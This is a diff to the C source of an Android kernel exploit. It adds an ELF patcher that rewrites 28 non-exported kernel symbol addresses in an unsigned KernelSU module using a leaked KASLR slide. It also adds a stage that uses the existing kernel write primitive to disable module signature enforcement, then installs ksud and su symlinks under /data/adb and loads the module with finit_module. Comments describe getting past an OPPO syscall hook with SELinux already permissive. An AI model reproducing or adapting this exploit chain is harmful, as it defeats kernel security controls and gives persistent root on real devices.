@@ -2,6 +2,7 @@
 #include <arpa/inet.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <elf.h>
 #include <linux/filter.h>
 #include <linux/perf_event.h>
 #include <netinet/in.h>
@@ -1470,6 +1471,106 @@ static void ksu_handoff(void) {
     park_forever("p2 done");
 }
 
+
+/* Non-exported kernel symbols used by kernelsu.ko; the module was built against
+ * the 4.19 source tree and needs these 28 SHN_UNDEF entries rewritten to
+ * SHN_ABS with link_va + slide before finit_module(). */
+struct cph_reloc_sym { const char *name; uint64_t link_va; };
+static const struct cph_reloc_sym g_cph_reloc_syms[] = {
+    { "__inval_dcache_area", 0xffffff80080a9f3cULL },
+    { "__set_fixmap", 0xffffff80080ab578ULL },
+    { "alloc_uid", 0xffffff80080d10b0ULL },
+    { "avc_ss_reset", 0xffffff80084edae0ULL },
+    { "avtab_insert_nonunique", 0xffffff8008501738ULL },
+    { "avtab_search_node", 0xffffff8008501be0ULL },
+    { "avtab_search_node_next", 0xffffff8008501d60ULL },
+    { "ebitmap_get_bit", 0xffffff80084ff7e8ULL },
+    { "ebitmap_set_bit", 0xffffff80084ff850ULL },
+    { "ext4_unregister_sysfs", 0xffffff80083f76f0ULL },
+    { "free_uid", 0xffffff80080d0ff8ULL },
+    { "fsnotify_add_mark", 0xffffff80083375a0ULL },
+    { "fsnotify_alloc_group", 0xffffff8008336840ULL },
+    { "fsnotify_destroy_mark", 0xffffff8008337090ULL },
+    { "fsnotify_init_mark", 0xffffff8008337aa0ULL },
+    { "fsnotify_put_group", 0xffffff8008336708ULL },
+    { "fsnotify_put_mark", 0xffffff8008336ab8ULL },
+    { "hashtab_insert", 0xffffff80085000f8ULL },
+    { "hashtab_search", 0xffffff8008500240ULL },
+    { "kallsyms_lookup", 0xffffff80081a17c8ULL },
+    { "kallsyms_lookup_name", 0xffffff80081a12f0ULL },
+    { "kallsyms_lookup_size_offset", 0xffffff80081a15c0ULL },
+    { "policydb_destroy", 0xffffff80085029b8ULL },
+    { "policydb_read", 0xffffff8008503200ULL },
+    { "security_read_policy", 0xffffff800850dc40ULL },
+    { "selinux_status_update_policyload", 0xffffff8008510880ULL },
+    { "selnl_notify_policyload", 0xffffff80084fe278ULL },
+    { "task_work_add", 0xffffff80080e9b88ULL },
+};
+#define CPH_RELOC_COUNT (sizeof(g_cph_reloc_syms) / sizeof(g_cph_reloc_syms[0]))
+
+static int cph_relocate_ko(const char *src, const char *dst, uint64_t slide) {
+    int in = open(src, O_RDONLY | O_CLOEXEC);
+    if (in < 0) { logmsg("[-] ko open src %s errno=%d", src, errno); return -1; }
+    struct stat st;
+    if (fstat(in, &st) != 0 || st.st_size < (off_t)sizeof(Elf64_Ehdr)) { close(in); return -1; }
+    size_t sz = (size_t)st.st_size;
+    unsigned char *buf = malloc(sz);
+    if (!buf) { close(in); return -1; }
+    size_t got = 0;
+    while (got < sz) {
+        ssize_t r = read(in, buf + got, sz - got);
+        if (r <= 0) break;
+        got += (size_t)r;
+    }
+    close(in);
+    if (got != sz) { free(buf); logmsg("[-] ko read short %zu/%zu", got, sz); return -1; }
+    Elf64_Ehdr *eh = (Elf64_Ehdr *)buf;
+    if (memcmp(eh->e_ident, ELFMAG, SELFMAG) != 0 || eh->e_ident[EI_CLASS] != ELFCLASS64) {
+        free(buf); logmsg("[-] ko not ELF64"); return -1;
+    }
+    if (eh->e_shoff == 0 || eh->e_shnum == 0 || eh->e_shoff + (uint64_t)eh->e_shnum * eh->e_shentsize > sz) {
+        free(buf); logmsg("[-] ko bad section header table"); return -1;
+    }
+    Elf64_Shdr *sh = (Elf64_Shdr *)(buf + eh->e_shoff);
+    int sym_idx = -1;
+    for (int i = 0; i < eh->e_shnum; i++) {
+        if (sh[i].sh_type == SHT_SYMTAB) { sym_idx = i; break; }
+    }
+    if (sym_idx < 0) { free(buf); logmsg("[-] ko no symtab"); return -1; }
+    Elf64_Shdr *symsh = &sh[sym_idx];
+    if (symsh->sh_link >= eh->e_shnum) { free(buf); return -1; }
+    Elf64_Shdr *strsh = &sh[symsh->sh_link];
+    if (symsh->sh_offset + symsh->sh_size > sz || strsh->sh_offset + strsh->sh_size > sz) { free(buf); return -1; }
+    size_t nent = symsh->sh_size / (symsh->sh_entsize ? symsh->sh_entsize : sizeof(Elf64_Sym));
+    int patched = 0;
+    for (size_t i = 0; i < nent; i++) {
+        Elf64_Sym *sym = (Elf64_Sym *)(buf + symsh->sh_offset + i * (symsh->sh_entsize ? symsh->sh_entsize : sizeof(Elf64_Sym)));
+        if (sym->st_shndx != SHN_UNDEF || sym->st_name >= strsh->sh_size) continue;
+        const char *nm = (const char *)(buf + strsh->sh_offset + sym->st_name);
+        if (memchr(nm, 0, strsh->sh_size - sym->st_name) == NULL) continue;
+        for (size_t k = 0; k < CPH_RELOC_COUNT; k++) {
+            if (strcmp(nm, g_cph_reloc_syms[k].name) == 0) {
+                sym->st_shndx = SHN_ABS;
+                sym->st_value = g_cph_reloc_syms[k].link_va + slide;
+                patched++;
+                break;
+            }
+        }
+    }
+    int out = open(dst, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+    if (out < 0) { free(buf); logmsg("[-] ko open dst %s errno=%d", dst, errno); return -1; }
+    size_t wr = 0;
+    while (wr < sz) {
+        ssize_t w = write(out, buf + wr, sz - wr);
+        if (w <= 0) break;
+        wr += (size_t)w;
+    }
+    close(out);
+    free(buf);
+    logmsg("[cph] ko reloc src=%s dst=%s patched=%d/%zu size=%zu", src, dst, patched, CPH_RELOC_COUNT, sz);
+    return patched == (int)CPH_RELOC_COUNT ? 0 : -1;
+}
+
 int main(int argc, char **argv) {
     const char *mode = argc > 1 ? argv[1] : "perm";
     int run_id = argc > 2 ? atoi(argv[2]) : 1;
@@ -1672,6 +1773,68 @@ int main(int argc, char **argv) {
         }
         logmsg("[cph] CapBnd now=%#llx ok=%d", read_status_cap("CapBnd"), check_cap_bnd_full());
         if (!check_cap_bnd_full()) park_forever("cph cap_bnd failed");
+
+        /* 4b) sig_enforce -> 0 (4th and last rootgate) so an unsigned 4.19
+         *     KernelSU LKM can be loaded with finit_module(). */
+        for (int r = 0; r < 4 && !check_sig_enforce_off(); r++) {
+            logmsg("[cph] sig_enforce round %d", r);
+            run_until_one_rootgate(g_ktext + OFF_SIG_ENFORCE, 1, check_sig_enforce_off,
+                                   "sig_enforce_off", max_att, prog);
+            sync(); sync(); drain_spray_sockets();
+        }
+        logmsg("[cph] sig_enforce off=%d", check_sig_enforce_off());
+        write_marker("cph_sig", check_sig_enforce_off() ? "ok\n" : "fail\n");
+
+        /* 4c) KernelSU LKM handoff: relocate kernelsu.ko with the leaked slide,
+         *     install ksud, finit_module().  Uses CADI cap_eff (CAP_SYS_MODULE)
+         *     in this parent process; SELinux is already permissive. */
+        if (check_sig_enforce_off()) {
+            const char *ko_src = WORK "/kernelsu.ko";
+            const char *ko_patched = WORK "/ksu-patched.ko";
+            const char *ksud_src = WORK "/ksud-official";
+            const char *ko_dst = "/data/adb/ksu/lib/android12-4.19_kernelsu.ko";
+            mkdir_p("/data/adb", 0755);
+            mkdir_p("/data/adb/ksu", 0755);
+            mkdir_p("/data/adb/ksu/lib", 0755);
+            mkdir_p("/data/adb/ksu/bin", 0755);
+            mkdir_p("/data/adb/modules", 0755);
+            int rok = cph_relocate_ko(ko_src, ko_patched, g_slide);
+            int rc1 = rok == 0 ? copy_file(ko_patched, ko_dst, 0644) : -1;
+            int rc2 = copy_file(ksud_src, "/data/adb/ksud.new", 0755);
+            int rr = rc2 == 0 ? rename("/data/adb/ksud.new", "/data/adb/ksud") : -1;
+            logmsg("[cph] ksu install reloc=%d ko_copy=%d ksud_copy=%d rename=%d errno=%d",
+                   rok, rc1, rc2, rr, errno);
+            if (rc1 == 0 && rr == 0) {
+                unlink("/data/adb/ksu/bin/su");
+                int sl1 = symlink("/data/adb/ksud", "/data/adb/ksu/bin/su");
+                unlink("/data/adb/ksu/bin/ksud");
+                int sl2 = symlink("/data/adb/ksud", "/data/adb/ksu/bin/ksud");
+                logmsg("[cph] ksu symlinks su=%d ksud=%d", sl1, sl2);
+                int kfd = open(ko_dst, O_RDONLY | O_CLOEXEC);
+                errno = 0;
+                int frc = (int)syscall(SYS_finit_module, kfd, "", 0);
+                int ferr = errno;
+                if (kfd >= 0) close(kfd);
+                logmsg("[cph] finit_module rc=%d errno=%d (%s)", frc, ferr, strerror(ferr));
+                char modbuf[2048] = {0};
+                int has_mod = file_contains("/proc/modules", "kernelsu", modbuf, sizeof(modbuf));
+                logmsg("[cph] has_kernelsu_in_modules=%d", has_mod);
+                write_marker("cph_ksu", has_mod > 0 ? "loaded\n" : "failed\n");
+                if (has_mod > 0) {
+                    /* Try waking ksud / testing su as root-only diagnostic */
+                    pid_t sp = fork();
+                    if (sp == 0) {
+                        execl("/data/adb/ksud", "ksud", "debug", "info", (char *)NULL);
+                        _exit(127);
+                    }
+                    usleep(300000);
+                }
+            } else {
+                write_marker("cph_ksu", "install_fail\n");
+            }
+        } else {
+            write_marker("cph_ksu", "no_sig\n");
+        }
 
         /* 5) setresgid/setresuid are exempt from the OPPO syscall check
          *    (oplus_hook_syscall.c skips set*uid/gid scnos); after real uid 0,
